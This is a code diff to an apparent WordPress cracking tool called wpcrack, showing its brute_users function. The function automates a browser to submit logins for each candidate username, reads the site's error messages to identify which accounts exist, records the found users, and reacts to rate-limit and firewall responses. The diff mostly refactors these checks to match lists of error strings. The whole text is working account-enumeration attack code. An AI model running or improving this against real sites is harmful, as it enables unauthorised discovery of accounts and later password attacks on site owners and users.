@@ -19,6 +19,7 @@ import time
 from wpcrack.core.colors import *
 from wpcrack.core.core import (
         update_url, 
+        get_form_fields,
         get_wordlist, 
         divide_line,
         get_mode,
@@ -33,7 +34,7 @@ from wpcrack.triggers import (
         trigger_user_known,
         trigger_incorrect_password,
         trigger_waf,
-        error_429
+        app_errors
         )
 from selenium.webdriver.common.by import By
 
@@ -79,43 +80,49 @@ def brute_users(data:dict[str]):
                     )
             
             send_form(driver, user=user, password=default_password)
+            page_source = driver.page_source
+            
+            login_error = get_form_fields()["login_error"]
 
             try:
                 error = driver.find_element(By.ID, login_error).text
             except Exception as err:
                 page_source = driver.page_source
-                if error_429 in page_source:
-                    sys.exit(f"| {RED}{error_429}{RESET}")
-                    log_info(info=error_429)
+                for app_error in app_errors:
+                    if app_error in page_source:
+                        log_info(info=app_error)
                 if user not in page_source:
                     sys.exit(f"| {RED}unknown error...{RESET}")
                 else:
                     recording_user(file_name=result_file_name, user=user)
                     continue
-            log_info(info=f"user: {user}, error: {error}")
-
-            trigger = trigger_user_unknown.replace("[USER]", user)
-            if trigger in error:
-                print(
-                        f"| {RED}The form does not disclose "
-                        f"the presence of a user on the site{RESET}\n"
-                        f"| Trigger: {RED}{BOLD}{trigger}{RESET}"
+            
+            for user_unknown in trigger_user_unknown:
+                trigger = user_unknown.replace("[USER]", user)
+                if trigger in error:
+                    print(
+                            f"| {RED}The form does not disclose "
+                            f"the presence of a user on the site{RESET}\n"
+                            f"| Trigger: {RED}{BOLD}{trigger}{RESET}"
+                            )
+                    break
+            
+            for user_known in trigger_user_known:
+                trigger = user_known.replace("[USER]", user)
+                if trigger in error:
+                    print(
+                            f"| {RED}User {BOLD}{user}{RESET} {RED}"
+                            f"is not registered on this site{RESET}"
+                            )
+            for incorrect_password in trigger_incorrect_password:
+                trigger = incorrect_password.replace(
+                        "[USER]", user
                         )
-                break
-            trigger = trigger_user_known.replace("[USER]", user)
-            if trigger in error:
-                print(
-                        f"| {RED}User {BOLD}{user}{RESET} {RED}"
-                        f"is not registered on this site{RESET}"
-                        )
-            trigger = trigger_incorrect_password.replace(
-                    "[USER]", user
-                    )
-            if trigger in error:
-                print(
-                        f"| {GREEN}USER FOUND: {BOLD}{user}{RESET}"
-                        )
-                recording_user(file_name=result_file_name, user=user)
+                if trigger in error:
+                    print(
+                            f"| {GREEN}USER FOUND: {BOLD}{user}{RESET}"
+                            )
+                    recording_user(file_name=result_file_name, user=user)
     
     except KeyboardInterrupt:
         sys.exit(f"\n{RED}Exit...{RESET}")
